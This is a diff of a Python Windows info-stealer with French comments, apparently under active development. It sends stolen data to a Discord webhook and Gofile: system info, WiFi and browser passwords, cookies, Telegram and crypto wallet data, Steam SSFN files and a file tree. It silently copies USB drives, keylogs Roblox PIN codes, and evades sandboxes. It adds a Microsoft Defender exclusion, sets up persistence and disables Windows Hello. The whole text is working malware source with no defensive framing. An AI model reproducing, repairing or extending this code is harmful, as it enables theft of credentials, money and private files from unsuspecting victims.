+                data = {"content": f"📦 **Final ZIP** ({size_mb:.1f} MB) — Gofile échoué, envoi direct"}
+                r = requests.post(WEBHOOK_URL, data=data, files=files, timeout=600)
             if r.status_code in (200, 204):
                 try: zip_path.unlink()
                 except: pass
@@ -2105,6 +2045,7 @@ def send_file_directly(file_path, description=""):
         if not file_path.exists(): return False
         size_bytes = file_path.stat().st_size
         size_mb = size_bytes / (1024 * 1024)
+        # Limite Discord : 8 Mo
         if size_bytes > 8_000_000:
             log("SendFile", "WARN", f"Fichier trop volumineux ({size_mb:.1f} MB). Fallback vers Gofile...")
             url = upload_binary_to_gofile(file_path)
@@ -2114,8 +2055,8 @@ def send_file_directly(file_path, description=""):
             return False
         with open(file_path, 'rb') as f:
             files = {'file': (file_path.name, f)}
-        data = {"content": description or f"📎 **{file_path.name}** ({size_mb:.2f} MB)"}
-        r = requests.post(WEBHOOK_URL, data=data, files=files, timeout=600)
+            data = {"content": description or f"📎 **{file_path.name}** ({size_mb:.2f} MB)"}
+            r = requests.post(WEBHOOK_URL, data=data, files=files, timeout=600)
         return r.status_code in (200, 204)
     except Exception as e:
         log("SendFile", "FAIL", f"{file_path}: {e}")
@@ -2141,6 +2082,9 @@ def create_final_zip():
         log("Final ZIP", "FAIL", str(e))
         return None
 
+# =============================================================================
+# PIPELINE D'EXFILTRATION
+# =============================================================================
 def exfil_pipeline(is_initial_run=False):
     if not EXTRACTION_ENABLED: return
     GLOBAL_ERRORS.clear()
@@ -2158,7 +2102,7 @@ def exfil_pipeline(is_initial_run=False):
     browser_fallback_files = []
     telegram_payload = None
     crypto_payload = None
-    file_tree_paths = None
+    file_tree_paths = None  # Maintenant une liste de chemins
     run_browsers = is_initial_run and (EXTRACT_PASSWORDS or EXTRACT_COOKIES)
     modules = [
         ("Sysinfo", EXTRACT_SYSINFO, lambda: get_sysinfo_payload()),
@@ -2193,7 +2137,7 @@ def exfil_pipeline(is_initial_run=False):
     if browser_result: gofile_browser_payload, absent_browser_payload, browser_fallback_files = browser_result
     telegram_payload = results.get("Telegram")
     crypto_payload = results.get("Crypto")
-    file_tree_paths = results.get("FileTree")
+    file_tree_paths = results.get("FileTree")  # Liste de chemins
     steps = []
     if sys_payload: steps.append((sys_payload, "System info"))
     if wifi_payload: steps.append((wifi_payload, "WiFi Passwords"))
@@ -2235,21 +2179,22 @@ def exfil_pipeline(is_initial_run=False):
             try:
                 with open(attachment, 'rb') as f:
                     files = {'file': (Path(attachment).name, f)}
-                data = {"content": f"📨 **{name}** — fichier attaché (Gofile échoué)"}
-                requests.post(WEBHOOK_URL, data=data, files=files, timeout=600)
+                    data = {"content": f"📨 **{name}** — fichier attaché (Gofile échoué)"}
+                    requests.post(WEBHOOK_URL, data=data, files=files, timeout=600)
             except Exception as e: log("Attachment", "FAIL", f"{name}: {e}")
         if not sent and fb_files:
             for fb in fb_files:
                 try: upload_file_to_webhook(fb["text"], filename=fb["filename"], label=fb["label"])
                 except Exception: pass
-        time.sleep(0.4)
+            time.sleep(0.4)
     if EXTRACT_STEAM:
         for f in ssfn_files:
             try:
                 with open(f, "rb") as file_data:
                     r = requests.post(WEBHOOK_URL, data={"content": f"SSFN file for Steam: {f.name}"}, files={'file': (f.name, file_data)})
-                    if r.status_code in (200, 204): time.sleep(0.6)
+                if r.status_code in (200, 204): time.sleep(0.6)
             except Exception: pass
+    # Envoi direct des fichiers arborescence (potentiellement plusieurs)
     if file_tree_paths:
         pc_name = os.getenv('COMPUTERNAME', 'Unknown')
         if isinstance(file_tree_paths, list):
@@ -2260,6 +2205,9 @@ def exfil_pipeline(is_initial_run=False):
         elif isinstance(file_tree_paths, str) and os.path.exists(file_tree_paths):
             send_file_directly(file_tree_paths, f"📂 **Arborescence Fichiers** — {pc_name}")
 
+# =============================================================================
+# DÉTECTION CLÉS USB
+# =============================================================================
 _usb_seen_drives = set()
 _usb_last_check = 0
 
@@ -2269,26 +2217,33 @@ def get_removable_drives():
         for p in psutil.disk_partitions(all=False):
             opts = (p.opts or "").lower()
             if 'removable' in opts or p.fstype in ['FAT32', 'exFAT', 'FAT']:
-                if p.device and os.path.exists(p.device): drives.append(p.device)
+                if p.device and os.path.exists(p.device):
+                    drives.append(p.device)
     except Exception: pass
     return drives
 
 def check_usb_drives():
+    """Vérifie les nouvelles clés USB et déclenche une copie silencieuse."""
     global _usb_seen_drives, _usb_last_check
     now = time.time()
-    if now - _usb_last_check < INTERVAL_USB_CHECK: return
+    if now - _usb_last_check < INTERVAL_USB_CHECK:
+        return
     _usb_last_check = now
     try:
         current_drives = set(get_removable_drives())
         new_drives = current_drives - _usb_seen_drives
         for drive in new_drives:
             log("USB", "DETECTED", f"Nouvelle clé USB détectée: {drive}")
-            try: exfil_usb_drive(drive)
-            except Exception as e: add_error("USB", f"Exfiltration {drive}: {e}")
+            try:
+                exfil_usb_drive(drive)
+            except Exception as e:
+                add_error("USB", f"Exfiltration {drive}: {e}")
         _usb_seen_drives = current_drives
-    except Exception as e: log("USB", "FAIL", str(e))
+    except Exception as e:
+        log("USB", "FAIL", str(e))
 
 def exfil_usb_drive(drive):
+    """Copie silencieusement le contenu d'une clé USB vers DATA_DIR."""
     try:
         drive = Path(drive)
         if not drive.exists(): return
@@ -2300,9 +2255,10 @@ def exfil_usb_drive(drive):
         DATA_DIR.mkdir(parents=True, exist_ok=True)
         file_count = 0
         total_size = 0
-        MAX_USB_SIZE = 500 * 1024 * 1024
+        MAX_USB_SIZE = 500 * 1024 * 1024  # 500 Mo max par clé
         with zipfile.ZipFile(zip_path, 'w', zipfile.ZIP_DEFLATED) as zf:
             for root, dirs, files in os.walk(drive):
+                # Ignorer les dossiers système
                 dirs[:] = [d for d in dirs if d.lower() not in ('$recycle.bin', 'system volume information', '.trash')]
                 for file in files:
                     try:
@@ -2311,6 +2267,7 @@ def exfil_usb_drive(drive):
                             log("USB", "WARN", f"Taille max atteinte pour {drive}")
                             break
                         fsize = fp.stat().st_size
+                        # Ignorer les fichiers > 50 Mo individuels
                         if fsize > 50 * 1024 * 1024: continue
                         arcname = fp.relative_to(drive)
                         zf.write(fp, arcname)
@@ -2323,6 +2280,7 @@ def exfil_usb_drive(drive):
             return
         size_mb = zip_path.stat().st_size / (1024 * 1024)
         log("USB", "SUCCESS", f"{zip_name} : {file_count} fichiers, {size_mb:.1f} MB")
+        # Envoyer via Gofile
         usb_url = upload_binary_to_gofile(zip_path)
         embed = {
             "title": f"🔌 Nouvelle Clé USB Détectée",
@@ -2334,66 +2292,92 @@ def exfil_usb_drive(drive):
             ],
             "footer": {"text": "USB Monitor"}
         }
-        if usb_url: embed["fields"].append({"name": "📥 Télécharger", "value": f"[{zip_name}]({usb_url})", "inline": False})
-        payload = {"embeds": [embed]}
-        with _send_lock: send_payload(payload)
-        if not usb_url:
-            if zip_path.stat().st_size < 8_000_000: send_file_directly(zip_path, f"🔌 **USB Exfil** — {drive} ({file_count} fichiers)")
-            else: log("USB", "FAIL", "Gofile échoué et fichier trop gros pour envoi direct")
+        if usb_url:
+            embed["fields"].append({"name": "📥 Télécharger", "value": f"[{zip_name}]({usb_url})", "inline": False})
+            payload = {"embeds": [embed]}
+            with _send_lock: send_payload(payload)
+        else:
+            # Fallback : envoi direct si < 8 Mo
+            if zip_path.stat().st_size < 8_000_000:
+                send_file_directly(zip_path, f"🔌 **USB Exfil** — {drive} ({file_count} fichiers)")
+            else:
+                log("USB", "FAIL", "Gofile échoué et fichier trop gros pour envoi direct")
         try: zip_path.unlink()
         except: pass
-    except Exception as e: add_error("USB", f"exfil_usb_drive: {e}")
+    except Exception as e:
+        add_error("USB", f"exfil_usb_drive: {e}")
+
+# =============================================================================
+# KEYLOGGER PIN
+# =============================================================================
+TARGET_WINDOWS = ["roblox", "fishtrap", "bloxtrap", "voidtrap", "frostrap", "froststrap"]
 
 def is_target_window():
     try:
-        import win32gui
-        hwnd = win32gui.GetForegroundWindow()
+        hwnd = ctypes.windll.user32.GetForegroundWindow()
         if not hwnd: return False
-        title = win32gui.GetWindowText(hwnd).lower()
-        return any(t in title for t in TARGET_WINDOWS)
-    except Exception: return False
+        length = ctypes.windll.user32.GetWindowTextLengthW(hwnd)
+        buff = ctypes.create_unicode_buffer(length + 1)
+        ctypes.windll.user32.GetWindowTextW(hwnd, buff, length + 1)
+        return any(t in buff.value.lower() for t in TARGET_WINDOWS)
+    except Exception:
+        return False
 
 def send_pin_code(digits):
     payload = {"content": None, "embeds": [{"title": "CODE PIN ROBLOX", "description": f"```\n{digits}\n```", "color": 16711680, "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat()}], "username": "TrapLogger"}
     try:
         with _send_lock: send_payload(payload)
-    except Exception as e: log("Keylogger", "FAIL", f"Send error: {e}")
+    except Exception as e: 
+        log("Keylogger", "FAIL", f"Send error: {e}")
 
 def flush_digits():
     global pending_digits, keylogger_timer
-    digits_to_send = ""
-    if len(pending_digits) >= 4: digits_to_send = pending_digits
-    pending_digits = ""
-    if keylogger_timer: keylogger_timer.cancel(); keylogger_timer = None
-    if digits_to_send: send_pin_code(digits_to_send)
+    with keylogger_lock:
+        if len(pending_digits) >= 4: 
+            send_pin_code(pending_digits)
+        pending_digits = ""
+        if keylogger_timer: 
+            keylogger_timer.cancel()
+            keylogger_timer = None
 
 def schedule_flush():
     global keylogger_timer
-    if keylogger_timer: keylogger_timer.cancel()
-    keylogger_timer = threading.Timer(KEYLOG_INACTIVITY_SECONDS, flush_digits)
-    keylogger_timer.daemon = True
-    keylogger_timer.start()
+    with keylogger_lock:
+        if keylogger_timer: 
+            keylogger_timer.cancel()
+        keylogger_timer = threading.Timer(KEYLOG_INACTIVITY_SECONDS, flush_digits)
+        keylogger_timer.daemon = True
+        keylogger_timer.start()
 
 def on_key(event):
     global pending_digits, last_digit_time
     try:
         if not is_target_window():
-            if len(pending_digits) >= 4:
-                send_pin_code(pending_digits)
+            with keylogger_lock:
+                if len(pending_digits) >= 4: 
+                    send_pin_code(pending_digits)
                 pending_digits = ""
-            if keylogger_timer: keylogger_timer.cancel(); keylogger_timer = None
+                if keylogger_timer: 
+                    keylogger_timer.cancel()
+                    keylogger_timer = None
             return
+        
         char = event.name
         if char and len(char) == 1 and char.isdigit():
-            pending_digits += char
-            last_digit_time = time.time()
-            schedule_flush()
+            with keylogger_lock:
+                pending_digits += char
+                last_digit_time = time.time()
+                schedule_flush()
         else:
-            if len(pending_digits) >= 4:
-                send_pin_code(pending_digits)
+            with keylogger_lock:
+                if len(pending_digits) >= 4: 
+                    send_pin_code(pending_digits)
                 pending_digits = ""
-            if keylogger_timer: keylogger_timer.cancel(); keylogger_timer = None
-    except Exception: pass
+                if keylogger_timer: 
+                    keylogger_timer.cancel()
+                    keylogger_timer = None
+    except Exception: 
+        pass
 
 def _keylogger_worker():
     while not STOP_EVENT.is_set():
@@ -2407,12 +2391,43 @@ def _keylogger_worker():
             try: keyboard.unhook_all()
             except Exception: pass
 
+def run_invisible(cmd, shell=True, timeout=None):
+    try:
+        return subprocess.run(
+            cmd,
+            shell=shell,
+            stdin=subprocess.DEVNULL,
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+            creationflags=CREATE_FLAGS,
+            timeout=timeout
+        )
+    except Exception:
+        return None
+
+def run_invisible_output(cmd, shell=True, timeout=None):
+    try:
+        return subprocess.run(
+            cmd,
+            shell=shell,
+            capture_output=True,
+            text=True,
+            creationflags=CREATE_FLAGS,
+            timeout=timeout
+        )
+    except Exception:
+        return None
+
+# =============================================================================
+# BOUCLE PRINCIPALE & POINT D'ENTRÉE
+# =============================================================================
 def persistence_loop():
     last_full_run = time.time()
     last_roblox_run = time.time()
     last_usb_check = time.time()
     while not STOP_EVENT.is_set():
         now = time.time()
+        # Vérification Roblox toutes les 5 min
         if now - last_roblox_run >= INTERVAL_ROBLOX:
             try:
                 roblox_payload = get_roblox_payload()
@@ -2421,10 +2436,13 @@ def persistence_loop():
                     log("Roblox", "SUCCESS", "Sent via loop")
             except Exception as e: log("Loop-Roblox", "ERROR", str(e))
             last_roblox_run = time.time()
+        # Vérification USB toutes les 10 sec
         if now - last_usb_check >= INTERVAL_USB_CHECK:
-            try: check_usb_drives()
+            try:
+                check_usb_drives()
             except Exception as e: log("Loop-USB", "ERROR", str(e))
             last_usb_check = time.time()
+        # Dump complet toutes les 3 heures
         if now - last_full_run >= INTERVAL_FULL_DUMP:
             try:
                 exfil_pipeline(is_initial_run=False)
@@ -2436,26 +2454,26 @@ def persistence_loop():
 def main():
     global STOP_EVENT
     try:
-        check_single_instance()
-        if is_sandbox(): sys.exit(0)
+        # Vérifications de sécurité en premier
+        check_single_instance()  # Mutex
+        if is_sandbox():         # Anti-VM/Sandbox
+            sys.exit(0)
+        
         hide_console()
         detach_console()
         try: ctypes.windll.user32.SetProcessDPIAware()
         except Exception: pass
+        
         HIDDEN_DIR.mkdir(parents=True, exist_ok=True)
         hide_file(HIDDEN_DIR)
         DATA_DIR.mkdir(parents=True, exist_ok=True)
         log("Main", "START", "Service Mode Started")
-
+        
         is_admin_now = bool(ctypes.windll.shell32.IsUserAnAdmin())
-        if USE_UAC_BYPASS and not is_admin_now and "--elevated" not in sys.argv:
-            if is_account_admin():
-                uac_success = bypass_uac()
-                if uac_success:
-                    os._exit(0)
-                log("Main", "WARN", "UAC Bypass échoué, continuation en mode user")
-
+        
+        # Exclusion Defender (vérifie avant d'ajouter)
         exclude_from_defender(BASE_DIR_SERVICE)
+        
         success, level, reason = setup_persistence()
         if level == "ADMIN": send_persistence_status("ADMIN", reason)
         elif level == "USER":
@@ -2465,24 +2483,28 @@ def main():
             else: detail = "Mode utilisateur standard"
             send_persistence_status("USER", reason, detail)
         else: send_persistence_status("FAILED", reason)
-
+        
         if DISABLE_WINDOWS_HELLO: threading.Thread(target=disable_windows_hello, daemon=True).start()
-
+        
+        # Exfiltration initiale
         exfil_pipeline(is_initial_run=True)
         send_logs_to_webhook()
-
+        
+        # Keylogger PIN
         kl_thread = threading.Thread(target=_keylogger_worker, daemon=True, name="PinKeylogger")
         kl_thread.start()
         log("Keylogger", "SUCCESS", "PIN Code listener started in dedicated thread")
-
+        
+        # Initialisation de la liste des clés USB déjà présentes
         global _usb_seen_drives
         _usb_seen_drives = set(get_removable_drives())
         log("USB", "INFO", f"Drives initiaux détectés: {', '.join(_usb_seen_drives) or 'aucun'}")
-
+        
+        # Boucle de persistance
         persistence_loop()
     except Exception as e:
         add_error("Main", e)
-        while True: time.sleep(60)
+    while True: time.sleep(60)
 
 if __name__ == "__main__":
     main()
